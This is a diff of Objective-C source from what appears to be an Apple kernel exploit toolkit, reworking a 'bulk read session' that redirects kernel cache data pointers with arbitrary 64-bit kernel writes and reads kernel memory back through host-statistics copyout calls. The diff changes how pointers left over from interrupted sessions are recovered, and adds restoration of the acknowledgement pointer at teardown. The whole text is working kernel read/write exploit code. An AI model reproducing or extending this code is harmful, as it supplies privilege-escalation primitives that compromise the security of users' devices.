@@ -3960,28 +3960,10 @@ static void KSLideLogToContext(void *opaque, const char *message) {
                          code:84 error:error];
     }
 
-    kern_return_t hostReturn = KERN_FAILURE;
-    mach_msg_type_number_t hostCount = 0;
-    NSData *prime = HostStatisticsCacheCopy(
-        _profile->bulkReadFlavor, _profile->bulkReadCount,
-        kHostVMInfo64PrimeCalls, &hostReturn, &hostCount);
-    if (!prime || prime.length != windowSize) {
-        return [self fail:[NSString stringWithFormat:
-            @"bulk primary-cache prime failed kr=0x%x count=%u",
-            hostReturn, hostCount] code:84 error:error];
-    }
-    NSData *ackPrime = HostStatisticsCacheCopy(
-        _profile->bulkReadAckFlavor, _profile->bulkReadAckCount,
-        kHostVMInfo64PrimeCalls, &hostReturn, &hostCount);
-    if (!ackPrime || ackPrime.length != ackWindowSize) {
-        return [self fail:[NSString stringWithFormat:
-            @"bulk acknowledgement-cache prime failed kr=0x%x count=%u",
-            hostReturn, hostCount] code:84 error:error];
-    }
-
-    // Publish cleanup state before either record is frozen. A carrier error
-    // can still leave its mapped store visible, so teardown must be able to
-    // restore a partially configured session.
+    // Publish cleanup state before freezing either record. Freeze the
+    // acknowledgement and primary cache controls before calling
+    // HostStatisticsCacheCopy on the primary flavor so an interrupted prior
+    // session cannot trigger a kernel write into a drifted pointer.
     _bulkReadSessionActive = YES;
     _bulkReadControl = control;
     _bulkReadOriginalData = originalData;
@@ -3997,6 +3979,8 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     _bulkReadValuePollCount = 0;
     _bulkReadSessionStartTicks = mach_absolute_time();
 
+    kern_return_t hostReturn = KERN_FAILURE;
+    mach_msg_type_number_t hostCount = 0;
     NSError *ackError = nil;
     BOOL freezeAckLast = [self write64MaxAtAddress:ackControl
                                              value:UINT64_MAX
@@ -4005,8 +3989,8 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         [self write64MaxAtAddress:ackControl + 8 value:0x100
                             error:&ackError];
     NSData *ackFrozen = freezeAckCurrent ? HostStatisticsCacheCopy(
-        _profile->bulkReadAckFlavor, _profile->bulkReadAckCount, 1,
-        &hostReturn, &hostCount) : nil;
+        _profile->bulkReadAckFlavor, _profile->bulkReadAckCount,
+        kHostVMInfo64PrimeCalls, &hostReturn, &hostCount) : nil;
     if (!ackFrozen || ackFrozen.length != ackWindowSize) {
         NSError *cleanupError = nil;
         BOOL cleaned = [self endBulkReadSessionWithError:&cleanupError];
@@ -4041,47 +4025,18 @@ static void KSLideLogToContext(void *opaque, const char *message) {
                                       error:&ackError];
     }
     uint64_t observedPointer = 0;
+    BOOL needsPrimaryRecovery = NO;
     if (redirected) {
         _bulkReadAckCurrentData = primaryPointerField;
         _bulkReadAckPointerUncertain = NO;
         redirected = [self copyBulkReadAcknowledgedPointer:&observedPointer
                                                      error:&ackError];
         if (redirected && observedPointer != originalData) {
-            // A previously interrupted session (or a different kernel state)
-            // can leave the primary cache pointed somewhere other than the
-            // profile's data base.  Adopt the observed pointer as this
-            // session's baseline: every read retargets it before a copyout
-            // and teardown restores this observed value, so nothing depends
-            // on the profile value matching the live kernel state.
-            uint64_t observedEnd = 0;
-            BOOL adoptable =
-                IsCanonicalKernelAddress(observedPointer) &&
-                !__builtin_add_overflow(observedPointer,
-                                        (uint64_t)windowSize - 1,
-                                        &observedEnd) &&
-                IsCanonicalKernelAddress(observedEnd);
-            if (adoptable) {
-                [self emit:[NSString stringWithFormat:
-                    @"KBULK ADOPT primary=%@ expected=%@",
-                    Hex64(observedPointer), Hex64(originalData)]];
-                originalData = observedPointer;
-                _bulkReadOriginalData = originalData;
-                _bulkReadCurrentData = originalData;
-            } else {
-                redirected = NO;
-                ackError = [NSError errorWithDomain:KRWErrorDomain code:84
-                    userInfo:@{NSLocalizedDescriptionKey:
-                        [NSString stringWithFormat:
-                            @"acknowledgement cache observed %@ instead of %@",
-                            Hex64(observedPointer), Hex64(originalData)]}];
-            }
-        }
-        if (!redirected && !ackError) {
-            ackError = [NSError errorWithDomain:KRWErrorDomain code:84
-                userInfo:@{NSLocalizedDescriptionKey:
-                    [NSString stringWithFormat:
-                        @"acknowledgement cache observed %@ instead of %@",
-                        Hex64(observedPointer), Hex64(originalData)]}];
+            // Never adopt a drifted heap or proc pointer from an interrupted
+            // prior run as the baseline to restore and re-arm. Keep the
+            // profile's static cache buffer as _bulkReadOriginalData and
+            // recover control + 0x18 back to originalData while frozen.
+            needsPrimaryRecovery = YES;
         }
     }
     if (!redirected) {
@@ -4122,9 +4077,31 @@ static void KSLideLogToContext(void *opaque, const char *message) {
                 cleanupError.localizedDescription] : @""]
                          code:84 error:error];
     }
+    if (needsPrimaryRecovery) {
+        [self emit:[NSString stringWithFormat:
+            @"KBULK RECOVER primary=%@ restoring=%@",
+            Hex64(observedPointer), Hex64(originalData)]];
+        _bulkReadCurrentData = observedPointer;
+        _bulkReadPointerUncertain = YES;
+        NSError *recoverError = nil;
+        if (![self setBulkReadDataPointer:originalData
+                                 forceExact:YES
+                                      phase:@"recover"
+                                      error:&recoverError]) {
+            NSError *cleanupError = nil;
+            BOOL cleaned = [self endBulkReadSessionWithError:&cleanupError];
+            return [self fail:[NSString stringWithFormat:
+                @"bulk drifted primary-pointer restore failed: %@; cleanup=%@%@",
+                recoverError.localizedDescription ?: @"unknown",
+                cleaned ? @"PASS" : @"FAIL",
+                cleanupError ? [NSString stringWithFormat:@" (%@)",
+                    cleanupError.localizedDescription] : @""]
+                             code:84 error:error];
+        }
+    }
     NSData *frozen = HostStatisticsCacheCopy(
-        _profile->bulkReadFlavor, _profile->bulkReadCount, 1,
-        &hostReturn, &hostCount);
+        _profile->bulkReadFlavor, _profile->bulkReadCount,
+        kHostVMInfo64PrimeCalls, &hostReturn, &hostCount);
     if (!frozen || frozen.length != windowSize) {
         NSError *cleanupError = nil;
         BOOL cleaned = [self endBulkReadSessionWithError:&cleanupError];
@@ -5824,17 +5801,37 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         // primary data pointer directly and drop the session so every later
         // read falls back to the sealed path instead of failing forever.
         NSError *directError = nil;
-        BOOL directRestore = NO;
+        BOOL directRestore = YES;
+        BOOL needPrimary = _bulkReadPointerUncertain ||
+            _bulkReadCurrentData != _bulkReadOriginalData;
+        BOOL needAck = _bulkReadAckPointerUncertain ||
+            _bulkReadAckCurrentData != _bulkReadAckOriginalData;
         if (UsesComposedExactWrite(_profile) && _profile->zeroMapCount == 1) {
-            directRestore = [self bootstrapWrite64AtAddress:
-                _bulkReadControl + 0x18
-                                                   value:_bulkReadOriginalData
-                                                   error:&directError];
+            if (needPrimary) {
+                directRestore = [self bootstrapWrite64AtAddress:
+                    _bulkReadControl + 0x18
+                                                       value:_bulkReadOriginalData
+                                                       error:&directError];
+            }
+            if (directRestore && needAck) {
+                directRestore = [self bootstrapWrite64AtAddress:
+                    _bulkReadAckControl + 0x18
+                                                       value:_bulkReadAckOriginalData
+                                                       error:&directError];
+            }
         } else {
-            directRestore = [self write64MaxAtAddress:
-                _bulkReadControl + 0x18
-                                               value:_bulkReadOriginalData
-                                               error:&directError];
+            if (needPrimary) {
+                directRestore = [self write64AtAddress:
+                    _bulkReadControl + 0x18
+                                                 value:_bulkReadOriginalData
+                                                 error:&directError];
+            }
+            if (directRestore && needAck) {
+                directRestore = [self write64AtAddress:
+                    _bulkReadAckControl + 0x18
+                                                 value:_bulkReadAckOriginalData
+                                                 error:&directError];
+            }
         }
         _bulkReadSessionActive = NO;
         _bulkReadAckReady = NO;
